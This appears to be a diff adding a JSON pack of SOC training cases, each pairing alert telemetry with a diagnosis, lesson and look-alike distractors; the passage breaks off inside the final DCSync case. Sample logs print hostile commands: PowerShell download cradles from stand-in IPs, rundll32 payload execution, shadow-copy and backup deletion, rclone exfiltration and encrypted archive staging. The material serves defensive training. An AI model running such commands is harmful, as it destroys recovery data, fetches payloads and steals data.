@@ -1,0 +1,891 @@
+{
+ "pack": "soc",
+ "cases": [
+  {
+   "dx": "user_error_lockout",
+   "from": "Service desk escalation",
+   "subj": "h.okonkwo locked out 9 times since Monday",
+   "body": "User keeps getting locked out, sometimes minutes after we unlock her. She's worried someone is attacking her account. Can the SOC check?",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Account",
+       "Caller Computer Name"
+      ],
+      "rows": [
+       [
+        "Mon 09:02",
+        "4740 A user account was locked out",
+        "h.okonkwo",
+        "EXCH01"
+       ],
+       [
+        "Mon 13:47",
+        "4740 A user account was locked out",
+        "h.okonkwo",
+        "EXCH01"
+       ],
+       [
+        "Tue 08:15",
+        "4740 A user account was locked out",
+        "h.okonkwo",
+        "EXCH01"
+       ],
+       [
+        "Wed 10:31",
+        "4740 A user account was locked out",
+        "h.okonkwo",
+        "EXCH01"
+       ]
+      ]
+     },
+     "note": "All 9 lockouts name the on-prem Exchange server as the caller."
+    },
+    "signin": {
+     "table": {
+      "columns": [
+       "Time",
+       "Server",
+       "Request",
+       "User",
+       "Device",
+       "Client IP",
+       "Status"
+      ],
+      "rows": [
+       [
+        "Wed 10:27:02",
+        "EXCH01 (IIS)",
+        "POST /Microsoft-Server-ActiveSync",
+        "h.okonkwo",
+        "iPhone (ActiveSync)",
+        "10.40.2.71",
+        "401"
+       ],
+       [
+        "Wed 10:29:05",
+        "EXCH01 (IIS)",
+        "POST /Microsoft-Server-ActiveSync",
+        "h.okonkwo",
+        "iPhone (ActiveSync)",
+        "10.40.2.71",
+        "401"
+       ],
+       [
+        "Wed 10:31:03",
+        "EXCH01 (IIS)",
+        "POST /Microsoft-Server-ActiveSync",
+        "h.okonkwo",
+        "iPhone (ActiveSync)",
+        "10.40.2.71",
+        "401"
+       ]
+      ]
+     },
+     "note": "10.40.2.71 is on the staff Wi-Fi. No failures from any external address."
+    },
+    "change": "Self-service portal: h.okonkwo changed her password Monday 08:12 (expired).",
+    "ask": "\"I changed my password Monday because it expired. My phone keeps asking me for something about mail, I just close it.\"",
+    "ti": "No external IPs involved."
+   },
+   "key": [
+    "ad",
+    "signin"
+   ],
+   "why": "Every lockout comes from the Exchange server, and behind it is the user's own phone on the staff Wi-Fi retrying her old password over ActiveSync since Monday's password change. Nobody is attacking her.",
+   "lesson": "Lockouts right after a password change: read the Caller Computer Name in event 4740, then find the device behind that server. Phones, mapped drives and saved credentials keep replaying the old password.",
+   "topics": [
+    "Account lockout",
+    "Active Directory"
+   ],
+   "near": {
+    "brute_force": "Brute force comes from an attacker's address trying many passwords. Where do these failures actually start?"
+   }
+  },
+  {
+   "dx": "svc_account_misconfig",
+   "from": "SIEM alert",
+   "subj": "svc-report failing logons on APP12 like clockwork",
+   "body": "Alert: more than 50 failed logons for one account in 24 h. Account CORP\\svc-report, source APP12 (10.10.5.32). 96 failures, exactly 15 minutes apart.",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Account",
+       "Logon Type",
+       "Status",
+       "Workstation",
+       "Caller Process"
+      ],
+      "rows": [
+       [
+        "06:00:01",
+        "4625",
+        "svc-report",
+        "4 (Batch)",
+        "0xC000006A",
+        "APP12",
+        "C:\\Windows\\System32\\svchost.exe"
+       ],
+       [
+        "06:15:01",
+        "4625",
+        "svc-report",
+        "4 (Batch)",
+        "0xC000006A",
+        "APP12",
+        "C:\\Windows\\System32\\svchost.exe"
+       ],
+       [
+        "06:30:01",
+        "4625",
+        "svc-report",
+        "4 (Batch)",
+        "0xC000006A",
+        "APP12",
+        "C:\\Windows\\System32\\svchost.exe"
+       ]
+      ]
+     },
+     "note": "0xC000006A = wrong password. Service accounts use a password policy without lockout, so the account never locks."
+    },
+    "change": "CHG-8801: Q4 rotation of all svc-* passwords, done 2026-12-02. Task list updated IIS app pools and Windows services; the APP12 scheduled task 'KPI export' is not on the list.",
+    "edr": "APP12: scheduled task 'KPI export' runs every 15 min as svc-report and ends with 0x8007052E (logon failure). No other process uses the account. No interactive logons.",
+    "context": "APP12: BI reporting server, owner BI team. Users have reported the KPI dashboard is stale since Tuesday.",
+    "ti": "No external IPs involved."
+   },
+   "key": [
+    "ad",
+    "change"
+   ],
+   "why": "The scheduled task still stores the password from before Tuesday's rotation and tries it every 15 minutes. Same internal source, batch logon type, perfect regularity, starting right after the change.",
+   "lesson": "Failures from one internal server at a fixed interval right after a password rotation = stale stored credential. Find the task, service or app pool that holds it, and move service accounts to gMSAs so rotations stop breaking things.",
+   "topics": [
+    "Service accounts",
+    "Windows logon events"
+   ],
+   "near": {
+    "brute_force": "An attacker doesn't guess exactly every 15 minutes from your own reporting server, starting the day after a rotation."
+   }
+  },
+  {
+   "dx": "brute_force",
+   "from": "SIEM alert",
+   "subj": "Thousands of failed logons on internet-facing JUMP02",
+   "body": "4625 count on JUMP02 (public 192.0.2.80, NAT to 10.20.1.12) went from about 10 a day to 8,900 in the last 6 hours, nearly all for the account 'administrator'.",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Account",
+       "Logon Type",
+       "Status",
+       "Source Network Address",
+       "Workstation Name"
+      ],
+      "rows": [
+       [
+        "11:02:14",
+        "4625",
+        "administrator",
+        "3",
+        "0xC000006A",
+        "203.0.113.211",
+        "WIN-K3J9"
+       ],
+       [
+        "11:02:15",
+        "4625",
+        "administrator",
+        "3",
+        "0xC000006A",
+        "203.0.113.211",
+        "WIN-K3J9"
+       ],
+       [
+        "11:02:15",
+        "4625",
+        "administrator",
+        "3",
+        "0xC000006A",
+        "203.0.113.212",
+        "WIN-K3J9"
+       ],
+       [
+        "11:02:16",
+        "4625",
+        "admin",
+        "3",
+        "0xC0000064",
+        "203.0.113.211",
+        "WIN-K3J9"
+       ]
+      ]
+     },
+     "note": "~8,900 attempts, 98% against 'administrator', from 2 source IPs. No 4624 success from either IP."
+    },
+    "proxy": "Firewall: inbound TCP 3389 allowed from any to 192.0.2.80. Rule 'Temp vendor access', created 2026-10-14, no expiry.",
+    "context": "JUMP02: vendor jump host. The built-in Administrator account is enabled, and the account lockout policy does not apply to it on this host.",
+    "ti": "203.0.113.211 and 203.0.113.212: widely reported for RDP scanning and password guessing.",
+    "related": "None for these IPs."
+   },
+   "key": [
+    "ad",
+    "proxy"
+   ],
+   "why": "An exposed RDP port is being hammered with thousands of password guesses against a single account that never locks out. One account, many passwords, from two IPs: brute force. So far nothing has succeeded.",
+   "lesson": "One account x thousands of passwords = brute force; check for any 4624 success from the same sources. Never expose RDP directly: put it behind a VPN or gateway with MFA, and remove 'temporary' firewall rules.",
+   "topics": [
+    "T1110.001 Password Guessing",
+    "RDP exposure"
+   ],
+   "near": {
+    "password_spray": "Spraying spreads a few guesses over many accounts. This is one account taking thousands of guesses."
+   }
+  },
+  {
+   "dx": "credential_stuffing",
+   "from": "Customer portal WAF",
+   "subj": "Shop login failures up 30x from hundreds of residential IPs",
+   "body": "Shop login endpoint /api/login: 61,000 failed attempts in 2 hours from 740 IPs, each IP only a few attempts. Successful logins: 212 (a normal hour has about 400).",
+   "c": {
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "Src IP",
+       "Username",
+       "Result",
+       "User-Agent"
+      ],
+      "rows": [
+       [
+        "19:02:11",
+        "198.51.100.14",
+        "anna.m@mail.example",
+        "invalid password",
+        "Mozilla/5.0 (Windows NT 10.0)"
+       ],
+       [
+        "19:02:11",
+        "203.0.113.190",
+        "k.jones77@mail.example",
+        "unknown user",
+        "Mozilla/5.0 (Windows NT 10.0)"
+       ],
+       [
+        "19:02:12",
+        "192.0.2.61",
+        "petra.v@mail.example",
+        "success",
+        "Mozilla/5.0 (Windows NT 10.0)"
+       ],
+       [
+        "19:02:12",
+        "198.51.100.231",
+        "dj_marco@mail.example",
+        "unknown user",
+        "Mozilla/5.0 (Windows NT 10.0)"
+       ]
+      ]
+     },
+     "note": "62% of usernames don't exist in the customer database. Each username tried once, each with a different password."
+    },
+    "ti": "Credential-leak monitoring: 41 of 50 sampled username/password pairs appear in a public combo list from an unrelated site's breach.",
+    "context": "Customer accounts have no MFA. 31 accounts logged in successfully from the attacking IPs; 4 of them have since changed their delivery address.",
+    "related": "None.",
+    "signin": "Staff identity provider: no change. Only the customer shop is targeted."
+   },
+   "key": [
+    "proxy",
+    "ti"
+   ],
+   "why": "Each attempt uses a different username with its own password, many of the usernames don't even exist here, and the pairs match a leaked list from another site. Attackers are replaying breached credentials and hitting customers who reused passwords.",
+   "lesson": "Unique username+password pairs, many unknown usernames and distributed IPs = credential stuffing with breach data. Defend with bot protection, breached-password checks and MFA, and force resets on accounts that logged in.",
+   "topics": [
+    "T1110.004 Credential Stuffing",
+    "Web application security"
+   ],
+   "near": {
+    "password_spray": "A spray tries the same few common passwords on many accounts. Here every username comes with its own password."
+   }
+  },
+  {
+   "dx": "malicious_attachment",
+   "from": "EDR alert",
+   "subj": "Word spawned cmd.exe on WS-3102",
+   "body": "Alert: suspicious child process of WINWORD.EXE. User j.ferreira (Purchasing). Action: detected, process chain killed after 40 s.",
+   "c": {
+    "proc": "outlook.exe\n └─ WINWORD.EXE \"C:\\Users\\j.ferreira\\AppData\\Local\\Microsoft\\Windows\\INetCache\\Content.Outlook\\Q7J2\\Order_7781.docm\"\n     └─ cmd.exe /c powershell -w hidden -c \"iwr hxxp://198.51.100.34/o.png -OutFile $env:TEMP\\o.dll; rundll32 $env:TEMP\\o.dll,DllRegisterServer\"",
+    "email": {
+     "table": {
+      "columns": [
+       "Field",
+       "Value"
+      ],
+      "rows": [
+       [
+        "From",
+        "orders@supplier-mail.example (first time seen)"
+       ],
+       [
+        "Subject",
+        "PO 7781 revised"
+       ],
+       [
+        "Attachment",
+        "Order_7781.docm (macro-enabled)"
+       ],
+       [
+        "Verdict",
+        "Delivered (sandbox: timed out)"
+       ],
+       [
+        "Recipients",
+        "6 Purchasing users, 10:02"
+       ]
+      ]
+     }
+    },
+    "edr": "10:05:12 WINWORD.EXE spawned cmd.exe. 10:05:14 o.dll written to %TEMP%. 10:05:52 chain killed before o.dll loaded. No persistence created.",
+    "ask": "\"The document said 'Enable content to view the order', so I did.\"",
+    "hash": "o.dll: unsigned, prevalence 1, SHA256 0bad0bad0bad0bad0bad0bad0bad0bad0bad0bad0bad0bad0bad0bad0bad0bad (lab placeholder)."
+   },
+   "key": [
+    "proc",
+    "email"
+   ],
+   "why": "A macro-enabled order document from a never-seen sender ran a macro once content was enabled. Word started cmd and PowerShell to download a DLL and run it with rundll32. EDR killed the chain before the payload loaded.",
+   "lesson": "Office apps should never spawn cmd or PowerShell. Trace back to the document and email, purge it from every recipient, and block macros in files from the internet by policy.",
+   "topics": [
+    "T1566.001 Spearphishing Attachment",
+    "T1204.002 Malicious File"
+   ],
+   "near": {
+    "encoded_powershell": "PowerShell is the second stage. What started it, and how did that arrive?"
+   }
+  },
+  {
+   "dx": "oauth_consent_phish",
+   "from": "Cloud app security alert",
+   "subj": "Legal user authorised an unfamiliar cloud app",
+   "body": "User s.marsh@corp.example gave the application 'DocuViewer Pro' delegated access. Publisher: unverified. Severity: Medium.",
+   "c": {
+    "cloudaudit": {
+     "table": {
+      "columns": [
+       "Time",
+       "Activity",
+       "Target",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "15:40",
+        "Consent to application",
+        "DocuViewer Pro",
+        "Scopes: Mail.Read Mail.Send Files.ReadWrite.All offline_access; consent type: user"
+       ],
+       [
+        "15:40",
+        "Add delegated permission grant",
+        "DocuViewer Pro",
+        "Principal: s.marsh"
+       ],
+       [
+        "15:52-16:30",
+        "MailItemsAccessed",
+        "s.marsh mailbox",
+        "1,820 items via DocuViewer Pro app ID, from 203.0.113.66"
+       ]
+      ]
+     }
+    },
+    "email": "15:31 from 'Scan Center <scan@docs-share.example>': 'You have 1 shared document'. Link points to the genuine login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=...&scope=Mail.Read+Mail.Send+Files.ReadWrite.All+offline_access",
+    "signin": "s.marsh: interactive sign-ins only from her usual laptop. No sign-ins from 203.0.113.66: the app uses its own refresh token.",
+    "ask": "\"It was a real Microsoft page, not a fake one, so I clicked Accept.\"",
+    "proxy": "No visits to lookalike login pages. No password entered anywhere unusual."
+   },
+   "key": [
+    "cloudaudit",
+    "email"
+   ],
+   "why": "The link led to the real Microsoft consent screen for an attacker's app. By accepting, the user gave it a token to read and send her mail and access her files, which it is using from an outside IP. No password was stolen, so a reset alone won't stop it.",
+   "lesson": "Consent phishing steals a token grant, not a password. Revoke the grant and the app's tokens, and restrict user consent to verified publishers and low-risk permissions.",
+   "topics": [
+    "T1528 Steal Application Access Token",
+    "Entra ID"
+   ],
+   "near": {
+    "phish_cred_harvest": "The link went to the genuine Microsoft page and no password was taken. What did she actually give away?"
+   }
+  },
+  {
+   "dx": "admin_script",
+   "from": "EDR alert",
+   "subj": "PowerShell with base64 command line run as SYSTEM on 14 servers",
+   "body": "Alert: PowerShell -EncodedCommand launched by SYSTEM. 14 hosts in OU Servers/Prod between 02:00 and 02:03.",
+   "c": {
+    "proc": "AgentSvc.exe (FleetOps endpoint management agent)\n └─ powershell.exe -NoProfile -NonInteractive -EncodedCommand RwBlAHQALQBIAG8AdABGAGkAeAAgAHwAIABTAGUAbABlAGMAdAAtAE8AYgBq...",
+    "alert": "Decoded (UTF-16LE): Get-HotFix | Select-Object HotFixID,InstalledOn | ConvertTo-Json | Out-File C:\\ProgramData\\FleetOps\\inv\\hotfix.json",
+    "change": "STD-0031: nightly patch inventory via FleetOps at 02:00, all servers. Script 'hotfix-inventory' v3, owner Server team. Re-enabled for the Prod OU yesterday after a fix.",
+    "edr": "powershell.exe made no network connections, wrote hotfix.json only and exited after 4 s.",
+    "hash": "AgentSvc.exe: signed 'FleetOps Inc.', on all 900 managed hosts.",
+    "related": "Same alert on the Test OU every night last month, all closed benign."
+   },
+   "key": [
+    "alert",
+    "change"
+   ],
+   "why": "Decoded, the command is a harmless patch inventory one-liner, launched by the signed management agent at its scheduled time under a standing change.",
+   "lesson": "Decode before you judge: -EncodedCommand is just base64 of UTF-16LE text. Ask admin teams to ship signed script files instead of encoded one-liners, so their tooling stops looking like an attacker's.",
+   "topics": [
+    "T1059.001 PowerShell",
+    "Tuning"
+   ],
+   "near": {
+    "encoded_powershell": "Decode it. What does the command actually do, and who launched it?"
+   }
+  },
+  {
+   "dx": "encoded_powershell",
+   "from": "Lucy, Reception",
+   "subj": "Blue window flashed after opening a shortcut from a zip",
+   "body": "Hi, I downloaded the 'Holiday rota' zip from a link in an email, double-clicked the file inside and a blue window flashed up and vanished. Nothing opened. Is my laptop OK?",
+   "c": {
+    "proc": "explorer.exe\n └─ powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADkAOQAvAGEAJwApAA==\n     (launched via Holiday_Rota.lnk)",
+    "edr": "AMSI script content: IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.99/a'). Second-stage script flagged by AMSI and blocked; powershell.exe terminated.",
+    "hash": "Holiday_Rota.lnk: target powershell.exe with the arguments above, icon borrowed from a PDF reader.",
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "User",
+       "URL",
+       "Category",
+       "Bytes in"
+      ],
+      "rows": [
+       [
+        "11:40:02",
+        "l.grant",
+        "hxxps://files.share-drop.example/rota.zip",
+        "File sharing",
+        "2,114"
+       ],
+       [
+        "11:40:31",
+        "l.grant",
+        "http://198.51.100.99/a",
+        "Uncategorized",
+        "18,204"
+       ]
+      ]
+     }
+    },
+    "email": "'Holiday rota 2027' from an external address to 30 staff, with a link to the zip. Not from HR."
+   },
+   "key": [
+    "proc",
+    "edr"
+   ],
+   "why": "The 'rota' was a shortcut that started hidden PowerShell with a base64 command. Decoded, it downloads a script from a raw IP and runs it in memory (IEX + DownloadString). AMSI caught the second stage.",
+   "lesson": "A .lnk with a document icon that runs powershell -w hidden -enc is a classic first stage. Decode the base64 (UTF-16LE): IEX plus DownloadString is a download cradle. Isolate the host and find every recipient of the lure.",
+   "topics": [
+    "T1059.001 PowerShell",
+    "T1204.002 Malicious File"
+   ],
+   "near": {
+    "phish_cred_harvest": "No password was entered anywhere. What ran when she double-clicked?"
+   }
+  },
+  {
+   "dx": "ransomware_precursor",
+   "from": "EDR alert",
+   "subj": "Critical: chain of high-risk Windows utilities on FILES03 at 03:10",
+   "body": "Alert: several high-risk system utilities run in sequence by one session. Account CORP\\adm-mwalsh. Action: detected only.",
+   "c": {
+    "proc": "PSEXESVC.exe\n ├─ cmd.exe /c vssadmin delete shadows /all /quiet\n ├─ cmd.exe /c wbadmin delete catalog -quiet\n ├─ cmd.exe /c bcdedit /set {default} recoveryenabled No\n └─ cmd.exe /c bcdedit /set {default} bootstatuspolicy ignoreallfailures",
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "03:10:44",
+        "Process",
+        "vssadmin delete shadows /all /quiet"
+       ],
+       [
+        "03:10:51",
+        "Process",
+        "wbadmin delete catalog -quiet"
+       ],
+       [
+        "03:11:02",
+        "Process",
+        "bcdedit (2 commands)"
+       ],
+       [
+        "03:12:30",
+        "Service stop",
+        "'VaultBackup Agent' stopped by adm-mwalsh"
+       ]
+      ]
+     },
+     "note": "No mass file writes or renames yet."
+    },
+    "ad": "4624 Logon Type 3 for adm-mwalsh on FILES03 from WS-1475 at 03:09.",
+    "context": "Mark Walsh (IT admin) is on annual leave 2026-11-28 to 2026-12-12. WS-1475 is a shared training-room PC.",
+    "related": "WS-1475: 'Suspicious LSASS access' two days ago, closed as false positive."
+   },
+   "key": [
+    "proc",
+    "ad"
+   ],
+   "why": "Someone using an admin account whose owner is on leave deleted shadow copies and the backup catalog, disabled Windows recovery and stopped the backup agent. These steps remove every way to recover, and they are what ransomware operators do just before encrypting.",
+   "lesson": "Shadow copy deletion, backup catalog wipes and disabled recovery mean encryption is minutes away. Treat it as an active incident: isolate, disable the account and protect backups now. Don't wait for encrypted files.",
+   "topics": [
+    "T1490 Inhibit System Recovery",
+    "Ransomware"
+   ],
+   "near": {
+    "ransomware_encryption": "No files have been encrypted yet. What are these commands preparing for?",
+    "psexec_lateral": "PsExec is how they got there. What did they run?"
+   }
+  },
+  {
+   "dx": "psexec_lateral",
+   "from": "SIEM correlation",
+   "subj": "Same short-lived service on 9 servers within 4 minutes",
+   "body": "Service installs on more than 5 hosts by one account in 10 min. Account CORP\\hd-tech04. Service names are random 8-letter strings, 03:31-03:35.",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Host",
+       "Event",
+       "Service Name",
+       "Image Path",
+       "Account"
+      ],
+      "rows": [
+       [
+        "03:31:10",
+        "SRV-APP01",
+        "7045",
+        "kqhvbsnd",
+        "%SystemRoot%\\kqhvbsnd.exe",
+        "LocalSystem"
+       ],
+       [
+        "03:31:42",
+        "SRV-APP02",
+        "7045",
+        "ptlwzqao",
+        "%SystemRoot%\\ptlwzqao.exe",
+        "LocalSystem"
+       ],
+       [
+        "03:32:15",
+        "SRV-SQL01",
+        "7045",
+        "mbdyrcje",
+        "%SystemRoot%\\mbdyrcje.exe",
+        "LocalSystem"
+       ],
+       [
+        "...",
+        "(6 more servers)",
+        "7045",
+        "...",
+        "...",
+        "LocalSystem"
+       ]
+      ]
+     }
+    },
+    "edr": "On each server: 4624 Logon Type 3 from WS-0915 as hd-tech04, file written to ADMIN$, service started, ran 'cmd.exe /c net group \"Domain Admins\" /domain > C:\\Windows\\Temp\\o.txt', service deleted within 20 s.",
+    "proxy": "Firewall: SMB (445) from WS-0915 to 9 servers between 03:31 and 03:35. Help-desk PCs don't normally talk SMB to servers.",
+    "context": "hd-tech04: help-desk technician, works 08:00-17:00. A 2022 GPO mistakenly gives the help-desk group local admin on all servers. WS-0915: help-desk PC.",
+    "ask": "Technician: \"I was asleep. I don't even have rights on servers... do I?\""
+   },
+   "key": [
+    "ad",
+    "edr"
+   ],
+   "why": "From a help-desk PC at 3 a.m., a binary was copied to ADMIN$ on 9 servers, registered as a randomly named service, run as SYSTEM and deleted. That is PsExec-style remote service execution with a stolen account that has too many rights.",
+   "lesson": "Service binary copied to ADMIN$, started and removed within seconds = remote service execution over SMB. Find the source host and account; workstation-to-server SMB at night is a strong signal. Also review who has local admin on servers.",
+   "topics": [
+    "T1569.002 Service Execution",
+    "T1021.002 SMB/Windows Admin Shares"
+   ],
+   "near": {
+    "ad_recon": "They did run discovery commands, but how did those commands get onto 9 servers?"
+   }
+  },
+  {
+   "dx": "dev_tooling",
+   "from": "EDR alert",
+   "subj": "Never-seen executable accepting connections on DEV-LT-044",
+   "body": "Alert: rare process accepting inbound connections. Process OrderApi.exe, user a.kowalski. Prevalence: 1 host, first seen 40 minutes ago.",
+   "c": {
+    "proc": "devenv.exe (Visual Studio)\n └─ VsDebugConsole.exe\n     └─ C:\\Users\\a.kowalski\\source\\repos\\order-api\\bin\\Debug\\net8.0\\OrderApi.exe",
+    "hash": "OrderApi.exe: unsigned, compiled 40 minutes ago on this host (PDB path matches the local repo). No reputation, as expected for a fresh build.",
+    "edr": "Listening on 127.0.0.1:8443 and [::1]:8443 only. Inbound connections only from the local browser and the test runner. Outbound only to the internal NuGet feed.",
+    "context": "a.kowalski: software engineer, Orders team. DEV-LT-044 is in the 'Developer workstations' group.",
+    "ask": "\"That's our order API. I'm debugging it locally.\""
+   },
+   "key": [
+    "proc",
+    "edr"
+   ],
+   "why": "The 'rare unsigned binary' is a developer's own build, launched from Visual Studio's debugger and listening only on localhost. Prevalence 1 and no signature are exactly what a fresh build looks like.",
+   "lesson": "On developer machines, unsigned prevalence-1 binaries are normal. Check the parent chain (IDE or debugger), the build path, and whether it listens only on localhost. Use a developer detection profile rather than blanket exclusions.",
+   "topics": [
+    "Developer workstations",
+    "Tuning"
+   ],
+   "near": {
+    "trojanized_installer": "Nothing was downloaded or installed. Look at where this binary came from."
+   }
+  },
+  {
+   "dx": "phish_simulation",
+   "from": "Phish report button",
+   "subj": "Reported email: 'Parcel could not be delivered' - user clicked",
+   "body": "Reporter g.ahmed (Warehouse): 'I clicked the tracking link and got a cartoon saying Oops! Look again at the sender. Is this real?' 120 similar reports in the last hour.",
+   "c": {
+    "email": {
+     "table": {
+      "columns": [
+       "Field",
+       "Value"
+      ],
+      "rows": [
+       [
+        "From",
+        "Parcel Service <noreply@parcel-notify.example>"
+       ],
+       [
+        "Sending IP",
+        "192.0.2.150"
+       ],
+       [
+        "Header",
+        "X-PhishSim-Campaign: Q4-Parcel"
+       ],
+       [
+        "Gateway policy",
+        "Filtering bypassed: sender IP on 'Awareness vendor' allowlist"
+       ],
+       [
+        "Recipients",
+        "1,450 (all staff)"
+       ]
+      ]
+     }
+    },
+    "proxy": "GET hxxps://parcel-notify.example/t/9c1e... -> 302 to hxxps://parcel-notify.example/oops (category: Security awareness). No form posts, no downloads.",
+    "change": "SEC-AW-07: Q4 phishing simulation 'Parcel' by vendor AwareTrain, 2026-12-08 10:00-17:00, all staff. Approved by HR and CISO. SOC notified 12-01.",
+    "ti": "parcel-notify.example: registered to the awareness vendor and listed in its documentation as a simulation domain."
+   },
+   "key": [
+    "email",
+    "change"
+   ],
+   "why": "The message carries the awareness vendor's campaign header, comes from an allowlisted vendor IP, matches an approved simulation, and the link lands on a training page without asking for anything.",
+   "lesson": "Before launching a mass phishing response, check the awareness calendar and look for the simulation vendor's header or IP. Reported simulations are a win: thank the reporter and have the vendor's reports auto-close.",
+   "topics": [
+    "Security awareness",
+    "Email security"
+   ],
+   "near": {
+    "phish_cred_harvest": "Check the headers, the allowlist and the landing page. Did anything ask for a password?"
+   }
+  },
+  {
+   "dx": "data_staging",
+   "from": "EDR alert",
+   "subj": "7-Zip with -p switch run against HR share on FILES01",
+   "body": "Host FILES01, user CORP\\j.berg. Command: 7z.exe a -mx9 -v1g -p*** C:\\PerfLogs\\c.7z \\\\FILES01\\HR$\\*  Output: 14 volumes so far.",
+   "c": {
+    "proc": "rdpclip.exe / explorer.exe (RDP session from 10.30.6.19)\n └─ cmd.exe\n     └─ C:\\ProgramData\\7z.exe a -mx9 -v1g -pS3cr3t! C:\\PerfLogs\\c.7z \\\\FILES01\\HR$\\*",
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "22:01",
+        "FileCreate",
+        "C:\\ProgramData\\7z.exe (copied from \\\\10.30.6.19\\C$)"
+       ],
+       [
+        "22:04",
+        "FileCreate",
+        "C:\\PerfLogs\\c.7z.001 (1 GB)"
+       ],
+       [
+        "22:31",
+        "FileCreate",
+        "C:\\PerfLogs\\c.7z.014 (1 GB)"
+       ],
+       [
+        "22:33",
+        "Process",
+        "7z.exe still running"
+       ]
+      ]
+     },
+     "note": "No outbound transfers from FILES01 yet."
+    },
+    "ad": "4624 Logon Type 10 for j.berg on FILES01 from 10.30.6.19 at 21:58. j.berg has never logged on to a server before; 10.30.6.19 is WS-2201, assigned to another user.",
+    "context": "j.berg: payroll analyst, normally reaches HR$ through a mapped drive. HR says she is on holiday this week.",
+    "proxy": "No large uploads from FILES01 or 10.30.6.19 so far."
+   },
+   "key": [
+    "proc",
+    "edr"
+   ],
+   "why": "Someone using a payroll analyst's account RDP'd to the file server, brought in a 7-Zip binary and is packing the HR share into encrypted 1 GB volumes in an odd folder. Nothing has left yet: this is collection and staging before exfiltration.",
+   "lesson": "Password-protected, split archives in odd folders (PerfLogs, ProgramData, Recycle Bin) = staging before exfil. You may still be ahead of the theft: contain now and watch egress from the host.",
+   "topics": [
+    "T1560.001 Archive via Utility",
+    "T1074 Data Staged"
+   ],
+   "near": {
+    "exfil_cloud_storage": "Nothing has left the network yet. What stage is this?",
+    "backup_job": "Backups don't run as a payroll user over RDP into encrypted split archives in PerfLogs."
+   }
+  },
+  {
+   "dx": "exfil_cloud_storage",
+   "from": "CASB alert",
+   "subj": "40 GB to an unsanctioned cloud service from DB-RPT01",
+   "body": "Destination s3.drop-zone.example, process winupd.exe. Started 01:12, still running.",
+   "c": {
+    "proc": "svchost.exe (Task Scheduler, task 'WinUpd')\n └─ C:\\ProgramData\\wu\\winupd.exe copy D:\\Exports remote:corp-dump --transfers 16 --config C:\\ProgramData\\wu\\w.conf",
+    "hash": "winupd.exe: version info OriginalFilename 'rclone.exe'. Not a Windows component. Prevalence 1.",
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "Src",
+       "Dest",
+       "SNI",
+       "Bytes out"
+      ],
+      "rows": [
+       [
+        "01:12",
+        "10.10.8.21",
+        "198.51.100.180",
+        "s3.drop-zone.example",
+        "1.2 GB"
+       ],
+       [
+        "02:00",
+        "10.10.8.21",
+        "198.51.100.180",
+        "s3.drop-zone.example",
+        "19.8 GB"
+       ],
+       [
+        "03:00",
+        "10.10.8.21",
+        "198.51.100.180",
+        "s3.drop-zone.example",
+        "19.1 GB"
+       ]
+      ]
+     }
+    },
+    "edr": "w.conf defines an S3-compatible remote with an access key for an account that is not the company's. Task 'WinUpd' created at 00:58 by CORP\\svc-sqlrpt.",
+    "context": "DB-RPT01: reporting database server; D:\\Exports holds nightly customer extracts.",
+    "change": "No change, backup or migration involves DB-RPT01 or drop-zone.example."
+   },
+   "key": [
+    "hash",
+    "proxy"
+   ],
+   "why": "A renamed copy of a sync tool, started by a task created minutes earlier, is pushing customer extracts to an S3-compatible bucket owned by someone else. That is exfiltration to cloud storage, disguised as a Windows update.",
+   "lesson": "Check OriginalFilename: a renamed sync tool pushing to a bucket nobody in the company owns = exfiltration. Block the destination, kill the task, and assume the data is gone: start breach assessment.",
+   "topics": [
+    "T1567.002 Exfiltration to Cloud Storage",
+    "T1036 Masquerading"
+   ],
+   "near": {
+    "backup_job": "Your backup agent isn't a renamed sync tool pushing to a stranger's bucket."
+   }
+  },
+  {
+   "dx": "dcsync",
+   "from": "Identity threat detection",
+   "subj": "Domain controller sync traffic coming from WS-0623",
+   "body": "GetNCChanges request from a host that is not a domain controller. Account CORP\\svc-backupexec. Target DC01.",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Subject",
+       "Object",
+       "Properties"
+      ],
+      "rows": [
+       [
+        "13:21:04",
+        "4662",
+        "svc-backupexec",
+        "DC=corp,DC=example",
+        "{1131f6aa-9c07-11d1-f79f-00c04fc2dcd2} DS-Replication-Get-Changes"
+       ],
+       [
+        "13:21:04",
+        "4662",
+        "svc-backupexec",
+        "DC=corp,DC=example",
+        "{1131f6ad-9c07-11d1-f79f-00c04fc2dcd2} DS-Replication-Get-Changes-All"
+       ]
+      ]
+     },
+     "note": "Source 10.30.6.23 (WS-0623). Objects requested include krbtgt and every Domain Admin."
+    },
+    "context": "svc-backupexec was granted 'Replicating Directory Changes All' in 2021 for a backup product decommissioned in 2023. WS-0623: marketing laptop.",
+    "edr": "WS-0623 at 13:20: C:\\Users\\Public\\m64.exe run with runas /netonly as svc-backupexec. Unsigned, prevalence 1.",
+    "related": "WS-0623: Kerberoasting alert yesterday; svc-backupexec was one of the SPN accounts requested.",
+    "change": "No DC builds or replication changes scheduled."
+   },
+   "key": [
+    "ad",
+    "context"
+   ],
+   "why": "A marketing laptop used a service account that still has replication rights to ask DC01 for password data the way a domain controller would. The account's password was likely cracked after yesterday's Kerberoasting. The attacker now has every hash, including krbtgt.",
